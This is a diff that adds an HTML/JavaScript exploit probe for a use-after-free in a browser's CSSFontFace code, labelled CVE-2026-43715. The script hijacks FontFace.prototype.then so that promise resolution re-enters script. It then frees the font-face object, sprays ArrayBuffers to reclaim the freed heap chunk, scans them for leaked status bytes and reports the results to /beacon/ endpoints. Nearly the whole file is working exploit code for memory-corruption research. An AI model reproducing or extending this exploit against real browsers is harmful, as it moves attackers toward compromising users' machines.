@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>V951A CSSFontFace free canary</title></head>
+<body><pre id="out">V951A - prove-or-disprove the 192B CSSFontFace free/reclaim on 14.20 (CVE-2026-43715)</pre>
+<script>
+/* V951A (A-session)
+ *
+ * CVE-2026-43715 / 2.42 CSSFontFace.cpp:
+ *   setStatus() has NO protectedThis. It calls iterateClients(), which snapshots
+ *   Ref<Client>, then does `m_status = newStatus` and touches m_timeoutTimer.
+ *   A client callback (FontFace::fontStateChanged) resolves m_loadedPromise;
+ *   the thenable check re-enters JS. If that re-entry drops the last Ref to
+ *   CSSFontFace (*this), the post-callback code UAFs a 192B FastMalloc object.
+ *
+ * V696-V701: ALL-CLEAN (no 192B AB reclaim observed). Hypotheses:
+ *   H1: the Ref<Client> snapshot (FontFace) holds a Ref<CSSFontFace>, so *this*
+ *       is never freed while setStatus runs.
+ *   H2: V696 used a getter returning undefined (no real thenable assimilation);
+ *       timing/path differs from the CVE.
+ *   H3: 192B chunk reclaimed by engine internals, not our ABs.
+ *
+ * This probe:
+ *   op=thenable : getter returns a CALLABLE (real thenable assimilation path).
+ *                 The function receives (resolve,reject), does mutation+spray,
+ *                 then resolves.
+ *   op=getter   : V696-style (getter does mutation+spray, returns undefined).
+ *   op=ctl      : identical, no removal (must be ALL-CLEAN).
+ *   op=reset    : clear once-guards.
+ *
+ * Canary: scan 192/176/208/160/224/240/256 buffers for (a) byte 3 or 4 (enum
+ * Success/Failure) anywhere, (b) any non-zero. `m_status` is 1 byte; its exact
+ * 2.42 offset varies by layout, so we report the offset of every hit.
+ * No beacons between free and spray. Once-guarded (a reclaim can wedge load()).
+ */
+'use strict';
+var PARAM = {};
+try {
+  var parts = location.search.replace(/^\?/, '').split('&');
+  for (var qi = 0; qi < parts.length; qi++) {
+    if (!parts[qi]) continue;
+    var kv = parts[qi].split('=');
+    PARAM[kv[0]] = decodeURIComponent(kv[1] || '');
+  }
+} catch (e) {}
+
+var MODE = PARAM.op || 'thenable';
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+
+function st() {
+  try { if (window.localStorage) return window.localStorage; } catch (e) {}
+  try { if (window.sessionStorage) return window.sessionStorage; } catch (e) {}
+  return null;
+}
+var ST = st();
+function stGet(k) { try { return ST ? ST.getItem(k) : null; } catch (e) { return null; } }
+function stSet(k, v) { try { if (ST) ST.setItem(k, v); } catch (e) {} }
+
+function bks(tag, body) {
+  var u = '/beacon/V951A-' + tag + '?d=' +
+          encodeURIComponent(String(body == null ? '' : body).slice(0, 800)) +
+          '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); } catch (e) {}
+}
+
+function clearOnce() {
+  var n = 0, pref = ['v951c_', 'v696c_', 'v697c_', 'v698c_', 'v699c_', 'v700c_', 'v701c_'];
+  try {
+    var keys = [];
+    for (var k = 0; k < ST.length; k++) keys.push(ST.key(k));
+    for (var j = 0; j < keys.length; j++) {
+      for (var p = 0; p < pref.length; p++) {
+        if (keys[j] && keys[j].indexOf(pref[p]) === 0) { ST.removeItem(keys[j]); n++; break; }
+      }
+    }
+  } catch (e) {}
+  return n;
+}
+
+if (MODE === 'reset' || PARAM.reset === '1') {
+  bks('ORESET', 'cleared=' + clearOnce());
+  say('guards cleared.');
+  bks('OSTEP', 'op=reset,done=1');
+} else {
+  var onceKey = 'v951c_' + MODE;
+  var once = PARAM.once === '1';
+  if (once && stGet(onceKey) === '1') {
+    bks('OBLOCK', 'op=' + MODE);
+    say('BLOCKED (tap RESET)');
+  } else {
+    if (once) stSet(onceKey, '1');
+    bks('OBOOT', 'op=' + MODE);
+
+    var SIZES = [160, 176, 192, 208, 224, 240, 256];
+    var K = 24;            /* heavy spray per size */
+    var trigger = (MODE !== 'ctl');
+    var styleEl = null, faceRef = null;
+    var firedHere = false, done = false;
+    var map = [];
+
+    function hx(v) { return ('0' + v.toString(16)).slice(-2); }
+
+    function doFree(self) {
+      if (trigger) {
+        /* Drop every ref we control. CSSFontFace is still Ref'd by FontFace
+           (the client in the snapshot) in 2.42 - so this may NOT free it. */
+        try { if (styleEl) { styleEl.remove(); styleEl.textContent = ''; styleEl = null; } } catch (e) {}
+        try { document.fonts.delete(self); } catch (e) {}
+        try { if (faceRef) document.fonts.delete(faceRef); } catch (e) {}
+        faceRef = null;
+        try { document.body.offsetHeight; } catch (e) {}
+        /* drop our strong ref to the JS wrapper too */
+        try { if (window.__alive) window.__alive.length = 0; } catch (e) {}
+      }
+    }
+
+    function spray() {
+      map = [];
+      for (var si = 0; si < SIZES.length; si++) {
+        var size = SIZES[si];
+        for (var k = 0; k < K; k++) {
+          var ab = new ArrayBuffer(size);
+          map.push({ size: size, view: new Uint8Array(ab) });
+        }
+      }
+    }
+
+    function scan() {
+      if (done) return;
+      if (!map.length) return;
+      done = true;
+      var hits = [], enumHits = [];
+      for (var i = 0; i < map.length; i++) {
+        var v = map[i].view, nz = 0, first = -1, enums = [];
+        for (var j = 0; j < v.length; j++) {
+          if (v[j] !== 0) {
+            nz++; if (first < 0) first = j;
+            /* Status enum: Pending=0,Loading=1,TimedOut=2,Success=3,Failure=4 */
+            if (v[j] === 3 || v[j] === 4) enums.push(j + '=' + v[j]);
+          }
+        }
+        if (nz) {
+          var s = '', stop = Math.min(v.length, first + 40);
+          for (var j2 = first; j2 < stop; j2++) s += hx(v[j2]);
+          var rec = 'b' + i + '-s' + map[i].size + '-o' + first + '-n' + nz + '-' + s;
+          hits.push(rec);
+          if (enums.length) enumHits.push('b' + i + '-s' + map[i].size + ':' + enums.join(','));
+        }
+      }
+      if (!hits.length) {
+        bks('ALL-CLEAN', 'n=' + map.length + ',fired=' + (firedHere ? 1 : 0));
+        say('ALL-CLEAN n=' + map.length + ' fired=' + (firedHere ? 1 : 0));
+      } else {
+        bks('HIT', hits.join('_'));
+        if (enumHits.length) bks('ENUM', enumHits.join('_'));
+        say('HIT ' + hits.length + ' buffers');
+        if (enumHits.length) say('ENUM(3/4): ' + enumHits.join(' '));
+      }
+      bks('OSTEP', 'op=' + MODE + ',done=1');
+    }
+
+    function setup() {
+      var A = new FontFace('fa951', 'local(Helvetica)', { unicodeRange: 'U+0041' });
+      document.fonts.add(A);
+      void A.loaded;
+      window.__alive = [A];
+      faceRef = A;
+      styleEl = document.createElement('style');
+      styleEl.textContent = "@font-face { font-family: s951; src: local(Arial); unicode-range: U+0042; }";
+      document.head.appendChild(styleEl);
+      bks('SETUP', 'op=' + MODE);
+
+      Object.defineProperty(FontFace.prototype, 'then', {
+        configurable: true,
+        get: function () {
+          if (firedHere) return undefined;
+          firedHere = true;
+          var self = this;
+          if (MODE === 'getter') {
+            doFree(self);
+            spray();
+            if (trigger) { try { document.fonts.check('1em s951'); } catch (e) {} }
+            return undefined;
+          }
+          /* thenable: return a callable so promise assimilation invokes it */
+          return function (resolve, reject) {
+            try { doFree(self); spray(); if (trigger) { try { document.fonts.check('1em s951'); } catch (e) {} } } catch (e) {}
+            try { resolve('ok'); } catch (e2) { try { resolve(); } catch (e3) {} }
+          };
+        },
+        set: function () {}
+      });
+
+      bks('LOAD', 'op=' + MODE);
+      document.fonts.load('1em fa951, s951', 'AB').then(
+        function () { bks('RESOLVED', MODE); },
+        function (e) { bks('REJECTED', String(e && e.name)); }
+      );
+      setTimeout(scan, 80);
+      setTimeout(function () { if (!done) scan(); }, 500);
+      setTimeout(function () { if (!done) { done = true; bks('NOSCAN', 'fired=' + (firedHere?1:0)); bks('OSTEP','op='+MODE+',done=1'); } }, 1800);
+    }
+
+    if (document.readyState === 'complete' || document.readyState === 'interactive') setTimeout(setup, 0);
+    else document.addEventListener('DOMContentLoaded', setup);
+  }
+}
+</script>
+</body></html>
